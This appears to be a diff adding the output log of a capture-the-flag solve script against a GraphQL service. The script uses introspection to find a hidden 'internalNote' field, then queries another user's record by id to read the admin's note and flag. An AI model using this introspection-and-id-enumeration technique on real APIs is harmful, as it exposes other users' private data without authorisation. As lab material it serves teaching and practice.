@@ -1,0 +1,9 @@
+[*] What the front-end asks for
+    me: {'data': {'me': {'id': 2, 'username': 'alice'}}}
+[*] Introspection: list query fields and their arguments
+    query fields: [{"args": [], "name": "me"}, {"args": [{"name": "id", "type": {"kind": "NON_NULL", "name": null, "ofType": {"name": "Int"}}}], "name": "user"}]
+[*] Fields of the User type
+    User fields: {"__type": {"fields": [{"name": "id", "type": {"name": "Int"}}, {"name": "username", "type": {"name": "String"}}, {"name": "internalNote", "type": {"name": "String"}}]}}
+[*] user(id:) takes any id and internalNote is exposed. Ask for admin (id 1)
+    user 1: {'data': {'user': {'id': 1, 'internalNote': 'FLAG{introspection_reveals_hidden_fields}', 'username': 'admin'}}}
+[+] FLAG: FLAG{introspection_reveals_hidden_fields}
